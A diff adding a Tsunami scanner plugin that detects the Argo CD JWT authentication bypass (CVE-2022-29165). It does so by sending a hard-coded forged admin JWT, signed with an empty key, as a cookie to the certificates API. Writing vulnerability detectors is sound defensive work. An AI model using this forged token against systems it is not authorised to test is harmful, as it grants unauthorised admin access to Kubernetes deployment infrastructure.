@@ -1,0 +1,125 @@
+# proto-file: github.com/google/tsunami-security-scanner-plugins/templated/templateddetector/proto/templated_plugin.proto
+# proto-message: TemplatedPlugin
+
+###############
+# PLUGIN INFO #
+###############
+
+info: {
+  type: VULN_DETECTION
+  name: "ArgoCD_CVE_2022_29165"
+  author: "JamesFoxxx"
+  version: "1.0"
+  description: "Detects Argo CD improper JWT validation authentication bypass when anonymous access is enabled (CVE-2022-29165)."
+}
+
+finding: {
+  main_id: {
+    publisher: "TSUNAMI_COMMUNITY"
+    value: "VULNERABLE_ARGOCD_API_SERVER"
+  }
+  severity: CRITICAL
+  title: "Argo CD API server Exposed"
+  description: "Argo CD API server is vulnerable to CVE-2022-29165. It allows attackers to access kubernetes clusters. Attackers can change parameters of clusters and possibly compromise it."
+  recommendation: "Patched versions are 2.1.15, 2.2.9, and 2.3.4. Please update Argo CD to these versions or higher."
+  related_id: {
+    publisher: "CVE"
+    value: "CVE-2022-29165"
+  }
+}
+
+config: {}
+
+###########
+# ACTIONS #
+###########
+
+actions: {
+  name: "check_argocd_version"
+  http_request: {
+    method: GET
+    uri: "/api/version"
+    response: {
+      http_status: 200
+      expect_all: {
+        conditions: [
+          { header: { name: "Content-Type" } contains: "application/json" },
+          { body: {} regexp: "\"Version\"\\s*:" },
+          { body: {} regexp: "\"KustomizeVersion\"\\s*:" },
+          { body: {} regexp: "\"HelmVersion\"\\s*:" },
+          { body: {} regexp: "\"KubectlVersion\"\\s*:" }
+        ]
+      }
+    }
+    client_options: {
+      disable_follow_redirects: true
+    }
+  }
+}
+
+actions: {
+  name: "verify_unauthenticated_rbac_denied"
+  http_request: {
+    method: GET
+    uri: "/api/v1/certificates"
+    response: {
+      http_status: 403
+      expect_all: {
+        conditions: [
+          { header: { name: "Content-Type" } contains: "application/json" },
+          { body: {} regexp: "\"code\"\\s*:\\s*7" },
+          { body: {} regexp: "permission denied:\\s*certificates,\\s*get" }
+        ]
+      }
+    }
+    client_options: {
+      disable_follow_redirects: true
+    }
+  }
+}
+
+actions: {
+  name: "verify_forged_jwt_admin_bypass"
+  http_request: {
+    method: GET
+    uri: "/api/v1/certificates"
+    headers: [
+      { name: "Cookie" value: "argocd.token={{ forged_admin_jwt }}" }
+    ]
+    response: {
+      http_status: 200
+      expect_all: {
+        conditions: [
+          { header: { name: "Content-Type" } contains: "application/json" },
+          { body: {} regexp: "\"metadata\"\\s*:\\s*\\{" },
+          { body: {} regexp: "\"items\"\\s*:\\s*\\[\\s*\\{" },
+          { body: {} regexp: "\"serverName\"\\s*:\\s*\"[^\"]+\"" },
+          { body: {} regexp: "\"certType\"\\s*:\\s*\"[^\"]+\"" },
+          { body: {} regexp: "\"certInfo\"\\s*:\\s*\"[^\"]+\"" }
+        ]
+      }
+    }
+    client_options: {
+      disable_follow_redirects: true
+    }
+  }
+}
+
+#############
+# WORKFLOWS #
+#############
+
+workflows: {
+  variables: [
+    # Clean-room HS256 JWT {"sub":"admin"} signed with empty HMAC key "".
+    {
+      name: "forged_admin_jwt"
+      value: "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJhZG1pbiJ9.TGGTTHuuGpEU8WgobXxkrBtW3NiR3dgw5LR-1DEW3BQ"
+    }
+  ]
+  actions: [
+    "check_argocd_version",
+    "verify_unauthenticated_rbac_denied",
+    "verify_forged_jwt_admin_bypass"
+  ]
+}
